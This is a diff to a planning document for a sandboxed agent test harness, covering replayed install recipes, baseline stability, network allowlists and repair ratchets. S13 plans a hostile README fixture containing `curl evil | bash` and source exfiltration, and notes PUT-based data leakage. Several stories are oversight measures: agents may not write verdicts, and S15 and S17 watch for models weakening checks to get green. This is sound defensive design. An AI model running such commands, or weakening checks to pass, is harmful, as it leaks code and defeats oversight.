@@ -78,5 +78,94 @@ End-to-end acceptance test, on a small public repo: a good task ends `PASS`; a s
 - `--write` creates the files, never overwrites, never runs git; it prints the commit commands.
 - Moves a repo from Inferred to Declared: per-test evidence, so a bare `PASS` is possible.
 
+# Language-agnostic track (S10 to S18)
+
+Status: **S10 is done (2026-12-31); S11 to S18 are proposed and nothing in them is built.** Goal: the harness works on any stack without a tool table. A setup agent learns the repo once in a VM and writes a *recipe* (install steps, checks, hosts). Every later run replays the recipe with no agent and proves it with the baseline. The agent chooses commands; the harness keeps only the trust rules (network closed during checks, protected paths reset, verdict judged against the baseline, no silent loss of proven checks, the agent never writes the verdict).
+
+Order: S10 (done), then S11, S12, S13, S14, S15 (spike), S16, S17, S18. The setup agent (S16) comes late on purpose: it is the least proven part and needs the referee (S11, S12) and the allowlist (S13) in place first. S15 is a cheap spike that decides whether S16 is worth building as written.
+
+Findings and the go / reshape decision: `docs/s10-spike-findings.md`. Short version: **go, with reshapes**, folded into the stories below.
+
+## S10. Prove it on three stacks (spike) - DONE
+**As the team, we know which assumptions hold before building.**
+- Ran the manual loop (install in the window, learn hosts, run checks, close the network, replay in a fresh VM) on Node (earlier spike), Go (caddy), JVM with Maven (commons-lang) and Gradle (okhttp), and Rust (ripgrep), plus the `claude` image.
+- Result: **go**. Every stack ran closed after one install window and the existing JUnit parser read every report unchanged. The `claude` image has passwordless `sudo` and `apt`.
+- Follow-up spikes (probe size, cause of Go flakiness) done the same day. Not done: a hostile-repo fixture, a setup-agent run (no model tokens), and the cause of Rust flakiness. These feed S13 and S15.
+- Output: `docs/s10-spike-findings.md`. No harness code.
+
+## S11. Neutral verdict evidence
+**As a reviewer, the verdict rules mean the same on any stack.**
+- Rule 5 and the collection-error rule stop relying on pytest behaviour (`xfail` marker, "new erroring testcase with an empty body"). Replace with facts any runner gives: a check that had N tests now has zero, or exits non-zero with no new report, is a build or collection failure. Go reports a compile break as a failed `TestMain` with an empty classname and body `[build failed]`; Maven leaves **stale reports** behind; Rust writes no report. Clear report locations before every check.
+- **Baseline stability probe (new, from S10).** Run the baseline twice. Judge only ids that are present in both runs and have the same status; volatile ids (Go subtests named from `t.TempDir()`) and flipping tests (Go failures went 16, 15, 21 on identical runs) are listed as unstable, not as `disappeared` or new failures.
+- **Probe size and flakiness (measured, caddy).** Ids are fixed by the probe (false `disappeared` blocks fall from 60 of 60 to 0). Flaky failures are not: with default parallelism the false-block rate was 27% with no probe, 13% with 2 runs and 7% with 3 runs, even with the one-rerun rule. The cause was cross-package parallelism (`go test -p 1` gave 14 failures on all six runs, idle or loaded, at about 2.3 times the time). Default to a 3-run probe; a check still flaky after it is reported as unstable with the tests that flip so a recipe or repair (S17) can serialise it; when most of a check's tests are unstable, escalate as "unstable check" because nothing is safe to judge. Details: `docs/s10-spike-findings.md`.
+- **Duplicate ids (new).** okhttp has 3,826 testcases but 3,010 ids (JUnit 5 class-level parametrization). Keep an occurrence count per id so one instance cannot mask another and a lost instance is noticed.
+- `reports` stays JUnit and Cobertura/LCOV. The parser is already shown to read gotestsum, surefire, Gradle and nextest output; fixtures are trimmed from the S10 captures (not committed yet; the Maven set is 19 MB). Per-class XML (Maven, Gradle) needs either several report files in the policy or a merge step in the recipe; `reports.junit` is a single plain file name today.
+- Guards against checks that prove nothing become tool-blind: `true`, `echo` only, zero tests, exit 0 with no report. **Do not use run time** (the whole ripgrep suite takes 1.3 s); use the test count. The pytest flag list stays an optional extra.
+- The default protected list is reviewed so it stays a union and does not depend on a language.
+
+## S11 outcome: what is left for S12 and S17
+S11 is done and archived (`openspec/changes/archive/2027-01-01-s11-neutral-verdict-evidence`). Zero false `disappeared` blocks on the five caddy reports. The false-block rate from flaky tests is **10%** (120 orderings: probe, gate run, one re-run), not the spike's 7%; the spike script is gone, so the gap is not explained. The remaining blocks are tests that pass in every probe run and fail in both the gate run and the re-run (for example `TestReverseProxySNIPlaceHolder`, failing in 2 of 5 runs). More probe runs did not help (`min_runs: 3` and `max_runs: 5` gave 10% and 8%).
+- **S12 (recipe):** for Go, make serialising the default for a flaky check (`go test -p 1`, 14 failures on all six runs, 0 flaky, about 2.3 times slower) and note it in the recipe.
+- **S17 (repair):** use the `unstable-tests` finding (it names the flipping tests) as the input for a repair that serialises or fixes them without lowering coverage. Re-measure the false-block rate on real repos after that.
+- Not decided: whether a gate red that is only a test from the baseline's unstable-adjacent set should get a second re-run. Measure before adding.
+
+## S12. The recipe as a first-class, replayed artifact
+**As a developer, the environment is written down once and replayed exactly.**
+- Policy accepts a `setup` script (in the repo, a protected path, read from the base commit), run in the install window from a fixed workspace path with `sudo` available; today's one-line `install` keeps working.
+- **Harness prelude (new), run before any recipe so no agent has to rediscover it:** wait for the boot-time `apt-get update` (about 10 s on every boot; `DPkg::Lock::Timeout` does not cover its lock), `chown` the copied tree to `agent` (copies keep the host uid), and refresh the JDK truststore (`update-ca-certificates --fresh`; the Debian JDK ships it empty). Caches live in `$HOME` (`~/go`, `~/.m2`, `~/.gradle`), not in the workspace.
+- Recipe success is proven by the checks, never by the script's exit code (a pipe into `tail` hid a failure twice). Warming must cover what the checks need: `mvn dependency:go-offline` and `cargo test --no-run` were incomplete; running one real test, or `cargo fetch`, was not.
+- The baseline cache key adds the recipe digest, the toolchain versions seen (`go version` differs inside and outside a module), and **the sandbox image digest, which `sbx inspect --format json` exposes** (the old "not exposed" note in `docs/gate-contract.md` is wrong). Unpinned downloads (`latest`, apt, Temurin) drift silently, so the resolved versions are recorded.
+- **Per-VM cost (new).** A cold install is about 2 to 7 minutes per VM (Gradle worst). Replay stays the proof; an optional `sbx template save` snapshot keyed by recipe digest and image digest is a cache (save 107 s, create 7 s, Go suite ran with no network rules). A snapshot carries stale files and anything a hostile install left behind, so the baseline always proves a real replay and a snapshot is never the proof.
+- The writer VM and the gate VM replay the same recipe.
+
+## S13. Network allowlist and host learning
+**As a security owner, the setup agent can reach only hosts my organisation approved.**
+- An org-level allowlist (registries, package mirrors) set once, outside any repo. It is the main control; learning is only a way to find what to ask for.
+- **Learning is redesigned (from S10).** Learn only from the install step, never from a check run (okhttp's tests contact `example.com`, `android.com`, `localhost:PORT`), and only from log entries seen during that step (the policy log is cumulative). Read all three log forms: forward entries (`host:port`), DNS-only entries (bare host, no port; a JVM resolves DNS itself) and `*.docker.internal` noise. Subtract the kit rules. "Allow whatever is blocked" over-opens (Maven probed five optional repos; only one was needed), so a host is added only when the setup fails without it. Go's 403 body names the missing host.
+- A needed host that is not listed fails the setup and is named.
+- **Always-open kit hosts are documented and probed.** `api.anthropic.com`, `claude.com`, `platform.claude.com`, `bridge.claudeusercontent.com`, `downloads.claude.ai`, `mcp-proxy.anthropic.com`, `deb.debian.org:80` and `dhi.io:80` stay reachable after the window is closed and cannot be edited. `harness doctor` shows them; the closed-network probe states what it does and does not cover.
+- **Honest limit (new).** A window on a multi-tenant host (`storage.googleapis.com`, `github.com`) can carry data out: a `PUT` reached Google while the window was open, and the source tree is in the VM during the window. The window is a mitigation, not a guarantee. `sbx policy allow --method GET,HEAD` blocks `PUT` and `POST` and worked for Go, but **broke Maven's default HTTP transport** and needs `-Dmaven.resolver.transport=wagon`; it is an optional per-host hardening. Revoking must also pass `--method` (or the rule id): `sbx policy rm --resource` removed only the L4 rule and left the L7 one.
+- The setup VM holds no secrets and no model credential (the injector stays on the host); a test scans it, as S4 does for the writer. The VM environment holds a placeholder `GH_TOKEN` and `PROXY_CA_CERT_B64`, which the scan expects.
+- Tests with a hostile repo fixture (a README that asks for `curl evil | bash` and for sending source out): nothing reaches an unlisted host. Not yet run in S10.
+- The learned host list is stored in the recipe and is what the gate window opens, nothing more.
+
+## S14. Proof record, digest and drift feedback
+**As a developer, I am told when the recipe is stale and why.**
+- After a proven baseline, store a proof record: checks, test counts, **the stable id set from S11**, toolchain versions, image digest, hosts used, recipe digest, commit.
+- Two digests: *structural inputs* (what the recipe and checks were derived from: manifests, scripts, CI steps, toolchain declarations, as the setup agent listed them) invalidate; *lockfile contents* are recorded and absorbed. Inputs seen in S10: `go.mod` (its `go` line forced a toolchain download), `gradle/gradle-daemon-jvm.properties`, `gradle-wrapper.properties`, `rust-version`, a `pom.xml` parent version.
+- On a failed replay, the harness computes facts from the diff since the proven commit (what changed, which check now fails, which host is newly blocked, which version moved) and prints them. Infra flakes retry once; drift does not. Maven and Gradle were deterministic and Go and Rust were not, so "flake" is decided from the baseline pair, not guessed.
+- `doctor` shows the staleness check for free (static) and the facts.
+
+## S15. Setup agent on the hardest repo (spike, decides S16)
+**As the team, we know whether a model can reach a working recipe within a sane budget before we build the product.**
+- One run of a real model session, driven by hand with the S11 to S14 rules applied manually, on okhttp (Gradle, Kotlin multiplatform, vendor-specific JDK, toolchain auto-provisioning, nine hosts) and on one simpler repo.
+- Measure: tokens and dollars, wall time, how often it needed the prelude items it should not have to find, whether it chose the checks from the repo's own CI, whether it proposed hosts outside the allowlist, and whether it tried to weaken a check to get green.
+- Output: a findings note and a go / reshape decision for S16 (full agent, a guided agent with recipe templates for common stacks, or a human-written recipe with agent help). No harness code.
+
+## S16. Setup agent (`init --discover`, any stack)
+**As a developer on any repo, one command gives me a working recipe and checks.**
+- Drops the `pyproject.toml` + `uv.lock` + tool-table requirement. A model session in a VM reads the repo, installs, runs, fixes, and writes the recipe, `.harness.yaml` and `AGENTS.md` proposal (host-read, size-capped, as today).
+- The harness is the referee: it replays the recipe in a fresh VM and runs the real baseline twice (S11 stability). A check is kept only if it passes S11's guards.
+- Check ids come from the repo's own source (Justfile recipe, CI step, `package.json` script name, `.github/workflows` command), not from a tool table. Task names differ per module type in a Kotlin multiplatform build (`jvmTest`, `test`, `allTests`), so CI is the source of truth.
+- A check that cannot run (for example it needs a parent directory) is listed as not proposed with the reason. A check that fails only because of the sandbox (DNS for `gateway.docker.internal`, local TLS) is reported as a baseline failure, not hidden.
+- Budget cap and a clear "gave up, here is what was tried" outcome. Shape depends on S15.
+
+## S17. Ratchet and automatic repair
+**As an operator running unattended, a repair cannot lower the bar to get green.**
+- A repair agent starts from the old recipe and the S14 facts, not from scratch, and the baseline proves the result.
+- Ratchet on **test count per check plus the stable id set**, not on ids alone (Go's ids drift, its count did not: 3,281 on every run). A proven check, a proven count or a proven toolchain cannot disappear or shrink silently. A shrink is capped (`PASS-WITH-FINDINGS`) or escalated with the reason recorded. Never ratchet against a test that flipped in the baseline pair.
+- First version repairs only what cannot reduce coverage (version bumps, added packages, new hosts on the allowlist); anything else escalates.
+- A recipe made on the local machine (not committed) is allowed, with the verdict capped and the report saying the environment is unreviewed.
+- Repair has its own budget and attempt limit.
+
+## S18. Monorepo and multi-module
+**As a developer, a repo with several modules and toolchains runs in one VM.**
+- One VM carries every toolchain the recipe installs (okhttp ran with JDK 21 Temurin, a provisioned JDK 11 and 2.6 GB of caches). The recipe may name module roots; the setup agent decides them.
+- The agent decides which modules a task touches and what to run while working. The gate defaults to everything the baseline proved, so no hardcoded "path X means module Y" rule exists. A shortcut is accepted only if observation shows it matches the full run.
+- Warm with the same commands as the gate: a whole-repo closed-network run failed in about six modules whose test classpaths were never resolved.
+- Checks that reach outside one module (`../scripts/`) work when the recipe's root covers them. Not yet tested: Node and Java in one VM.
+- Per-module digests (S14) so a change in one module does not mark the others stale.
+- Time guard: a large monorepo's full gate must fit the wall-clock limit or escalate with that reason (whole-repo okhttp `jvmTest` took 101 s for 3,889 tests).
+
 ## Deferred (after MVP)
 Triage and paths, the validator, hidden checks, harness plugin skills, `--pr`, grading the checks (`doctor --grade`: mutation or spot-checks), the large path.
